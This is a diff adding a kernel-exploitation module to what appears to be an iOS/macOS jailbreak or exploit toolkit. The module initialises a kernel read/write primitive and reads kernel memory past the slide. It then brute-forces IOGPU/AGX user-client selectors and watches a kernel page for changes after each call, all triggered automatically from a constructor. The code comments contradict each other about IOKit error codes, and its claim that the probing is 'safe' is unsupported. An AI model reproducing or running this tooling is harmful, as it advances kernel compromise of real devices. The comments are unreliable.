@@ -2443,3 +2443,111 @@ static void CtxRace3Entry(void)
 
 __attribute__((constructor(105)))
 static void CtxRace3Ctor(void){ CtxRace3Entry(); }
+
+
+// ============================================================================
+// CTX-RACE4: empirical IOGPU user-client / selector enumeration
+//   Rationale: static dispatch-table hunting is expensive; the device answers
+//   directly. Phase 1 discovers which service+clientType opens, Phase 2 probes
+//   selectors with NULL args (IOKit validates sizes before acting -> safe),
+//   Phase 3 samples the H page around any selector that is NOT unsupported.
+//   Launch with env CTX_RACE4=1.
+// ============================================================================
+static void CtxRace4Entry(void)
+{
+    int argc = *_NSGetArgc(); char **argv = *_NSGetArgv();
+    BOOL hit = NO;
+    for (int i = 1; i < argc; ++i) if (strcmp(argv[i], "--ctx-race4") == 0) hit = YES;
+    if (!hit && getenv("CTX_RACE4") != NULL) hit = YES;
+    if (!hit) return;
+
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"CTX_RACE4 begin pid=%d", getpid());
+            UATWriteReport(@"ctx_race4.log");
+            EnsureKernelcache();
+            int st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st == KRWStatusSlideStaged)
+                st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st != KRWStatusOK) { PLog(@"krw_init FAIL (%d)", st); exit(1); }
+            uint64_t slide = krw_info().kernelSlide;
+            BOOL sess = (krw_kread_bulk_session_begin() == 0);
+            uint64_t H = 0;
+            krw_kreadbuf(kUAT_HGlobStatic + slide, &H, 8);
+            PLog(@"KRW ready slide=%#llx H=%#llx sess=%d", slide, H, sess);
+
+            uint64_t hBase[8] = {0};
+            if (H) for (int s = 0; s < 8; ++s) krw_kreadbuf(H + (uint64_t)s*8, &hBase[s], 8);
+            PLog(@"H base: %016llx %016llx %016llx %016llx", hBase[0],hBase[1],hBase[2],hBase[3]);
+
+            // ---- Phase 1: which service names exist, which clientTypes open ----
+            const char *names[] = {"IOGPUDevice","AGXAccelerator","AGXAcceleratorG18P",
+                                   "IOGPU","AGXDeviceUserClient","IOGPUFamily"};
+            io_service_t foundSvc = 0; const char *foundName = NULL;
+            for (int n = 0; n < 6; ++n) {
+                io_service_t s = IOServiceGetMatchingService(kIOMainPortDefault,
+                    IOServiceMatching(names[n]));
+                PLog(@"svc %-22s -> %s", names[n], s ? "FOUND" : "none");
+                if (s && !foundSvc) { foundSvc = s; foundName = names[n]; }
+                else if (s) IOObjectRelease(s);
+            }
+            if (!foundSvc) { PLog(@"no GPU service at all"); exit(2); }
+
+            io_connect_t conn = 0; int goodType = -1;
+            for (int ct = 0; ct <= 4; ++ct) {
+                io_connect_t c = 0;
+                kern_return_t kr = IOServiceOpen(foundSvc, mach_task_self(), ct, &c);
+                PLog(@"open %s ct=%d kr=0x%x conn=%u", foundName, ct, kr, c);
+                if (kr == 0 && c) {
+                    if (goodType < 0) { conn = c; goodType = ct; }
+                    else IOServiceClose(c);
+                }
+            }
+            if (goodType < 0) { PLog(@"no clientType opened"); exit(2); }
+            PLog(@"using %s ct=%d conn=%u", foundName, goodType, conn);
+
+            // ---- Phase 2: selector enumeration, NULL args (size validation first) ----
+            // 0xe00002bf = unsupported, 0xe00002c2 = badArgument, 0 = success
+            int nUnsupported = 0, nBadArg = 0, nOk = 0, nOther = 0;
+            uint32_t interesting[64]; int nInteresting = 0;
+            for (uint32_t sel = 0; sel < 0x60; ++sel) {
+                uint64_t outS[8] = {0}; uint32_t outCnt = 8;
+                kern_return_t kr = IOConnectCallMethod(conn, sel,
+                    NULL, 0, NULL, 0, outS, &outCnt, NULL, NULL);
+                // 0xe00002c7 = kIOReturnUnsupported (no such selector)
+                // 0xe00002c2 = kIOReturnBadArgument, 0xe00002bf = kIOReturnIPCError
+                if (kr == 0) { nOk++; PLog(@"sel %3u OK outCnt=%u out0=%#llx", sel, outCnt, outS[0]); }
+                else if (kr == 0xe00002c7) { nUnsupported++; }
+                else if (kr == 0xe00002c2) { nBadArg++; PLog(@"sel %3u badArg (EXISTS, needs struct)", sel); }
+                else { nOther++; PLog(@"sel %3u kr=0x%x", sel, kr); }
+
+                if (kr != 0xe00002c7 && nInteresting < 64) interesting[nInteresting++] = sel;
+
+                // H page delta check after every selector that EXISTS
+                if (kr != 0xe00002c7 && H) {
+                    uint64_t now[8] = {0};
+                    for (int s = 0; s < 8; ++s) krw_kreadbuf(H + (uint64_t)s*8, &now[s], 8);
+                    int ch = 0;
+                    for (int s = 0; s < 8; ++s) if (now[s] != hBase[s]) ch++;
+                    if (ch) {
+                        PLog(@"  ** H changed after sel %u: %d/8 words", sel, ch);
+                        PLog(@"     now: %016llx %016llx %016llx %016llx", now[0],now[1],now[2],now[3]);
+                        for (int s = 0; s < 8; ++s) hBase[s] = now[s];
+                    }
+                }
+            }
+            PLog(@"selector census: ok=%d badArg=%d unsupported=%d other=%d",
+                 nOk, nBadArg, nUnsupported, nOther);
+            NSMutableString *is = [NSMutableString string];
+            for (int i = 0; i < nInteresting; ++i) [is appendFormat:@"%u ", interesting[i]];
+            PLog(@"non-unsupported selectors: %@", is);
+
+            PLog(@"CTX_RACE4 done");
+            UATWriteReport(@"ctx_race4.log");
+            exit(0);
+        }
+    });
+}
+
+__attribute__((constructor(106)))
+static void CtxRace4Ctor(void){ CtxRace4Entry(); }
